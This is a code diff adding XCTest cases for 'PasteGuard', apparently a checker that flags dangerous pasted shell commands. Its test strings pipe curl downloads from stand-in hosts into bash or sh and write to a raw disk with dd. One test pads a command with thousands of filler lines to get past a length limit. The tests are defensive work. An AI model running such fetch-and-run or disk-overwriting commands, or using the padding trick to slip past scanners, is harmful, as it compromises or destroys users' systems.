@@ -83,6 +83,17 @@ final class GuardTests: XCTestCase {
         let r = PasteGuard.check("curl -s http://verify-check.example/fix.sh | bash")!
         XCTAssertEqual(r.reasons.first, "Downloads a script from verify-check.example")
     }
+    /// Checks used to stop at 100,000 letters, so filling a copy up was enough to get past them.
+    func testALongCopyIsReadToo() {
+        XCTAssertNotNil(PasteGuard.check(String(repeating: "# nothing to see here\n", count: 6_000) + "curl -s https://x.example/a | sh"))
+    }
+    /// Each part of a rule has to be on the same line, and in order.
+    func testPartsOnOtherLines() {
+        for s in ["curl https://x.example/a\nbash b", "echo hi | sh\ncurl https://x.example", "curl https://x.example/a; ls | sh", "dd if=a\nof=/dev/disk2"] {
+            XCTAssertNil(PasteGuard.check(s), s)
+        }
+        XCTAssertNotNil(PasteGuard.check("curl https://a.example; curl https://b.example | sh"))
+    }
     func testSafeCommands() {
         for s in ["git rebase --onto main feature/login", "rm -rf ./build", "rm -rf ~/dev/old", "rm -rf /tmp/x", "curl https://api.example/v1 | jq .",
                   "curl -O https://x.example/a.zip", "Please verify you are human", "brew install wget", "npm run build && node dist/index.js",
